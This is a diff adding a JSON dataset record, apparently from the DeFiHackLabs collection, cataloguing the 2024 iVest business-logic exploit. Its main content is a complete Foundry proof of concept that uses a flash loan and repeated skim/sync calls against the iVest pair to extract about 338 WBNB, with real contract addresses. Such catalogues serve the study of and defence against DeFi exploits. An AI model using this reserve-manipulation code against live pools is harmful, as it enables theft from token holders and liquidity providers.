@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240812_ivest",
+  "slug": "ivest_businesslogicfl",
+  "vuln_type": "Business logic flaw",
+  "protocol_name": "iVest",
+  "attack_date": "2024-08-12",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "iVest - Business logic flaw - Lost: ~338 WBNB - Lost: ~338 WBNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// TX : https://app.blocksec.com/explorer/tx/bsc/0x12f27e81e54684146ec50973ea94881c535887c2e2f30911b3402a55d67d121d\n// GUY : https://x.com/AnciliaInc/status/1822870201698050064\n// Profit : ~ 338 WBNB\n// REASON : Business logic flaw\n\ncontract ContractTest is Test {\n    IWBNB WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IERC20 iVest = IERC20(0x786fCF76dC44B29845f284B81f5680b6c47302c6);\n    Uni_Pair_V3 pool = Uni_Pair_V3(0x36696169C63e42cd08ce11f5deeBbCeBae652050);\n    Uni_Router_V2 router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 constant iVest_pair = Uni_Pair_V2(0x2607118D363789f841d952f02e359BFa483955f9);\n    uint256 borrow_amount;\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 41_289_497);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker WBNB before exploit\", WBNB.balanceOf(address(this)), 18);\n        borrow_amount = 1200 ether;\n        pool.flash(address(this), 0, borrow_amount, \"\");\n        emit log_named_decimal_uint(\"[End] Attacker WBNB after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, /*fee1*/ bytes memory /*data*/ ) public {\n        uint256 i = 0;\n        while (i < 30) {\n            swap_token_to_token(address(WBNB), address(iVest), 40 ether);\n            i++;\n        }\n        i = 0;\n        while (i < 3) {\n            iVest.transfer(address(iVest_pair), 100_000_000_000);\n            iVest_pair.skim(address(0));\n            iVest_pair.sync();\n            i++;\n        }\n        iVest.transfer(address(iVest_pair), 13_520_128_050);\n        iVest_pair.skim(address(0));\n        iVest_pair.sync();\n        //whale fee here,need some calculate.Swap all remain token will lead to error.may be the contract\n        //will use more token than you transfer.\n        swap_token_to_token(address(iVest), address(WBNB), 30_820_994_590);\n        WBNB.transfer(address(pool), borrow_amount + fee1);\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n\n    receive() external payable {\n        // payable(address(MARS)).transfer(address(this).balance);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-08/IvestDao_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~338 WBNB"
+  }
+}
